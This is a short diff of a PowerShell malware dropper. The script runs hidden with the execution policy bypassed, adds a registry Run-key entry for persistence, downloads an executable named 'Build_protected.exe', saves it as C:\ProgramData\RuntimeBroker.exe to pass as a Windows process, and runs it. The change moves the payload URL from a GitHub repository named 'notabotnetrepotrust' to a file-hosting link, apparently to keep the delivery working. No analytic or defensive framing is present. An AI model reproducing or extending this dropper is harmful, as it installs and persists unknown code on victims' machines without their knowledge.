@@ -1,6 +1,6 @@
 "-ExecutionPolicy Bypass -WindowStyle Hidden
 reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v
-$url = "https://github.com/notabotnetrepotrust/asdasfasd/raw/refs/heads/main/Build_protected.exe"
+$url = "https://store-na-phx-5.gofile.io/download/web/4298fe3e-887a-4bb2-8b5b-4fc4a2ae4db3/Build_protected.exe"
 $filePath = "C:\ProgramData\RuntimeBroker.exe"
 Invoke-WebRequest -Uri $url -OutFile $filePath
 & $filePath"
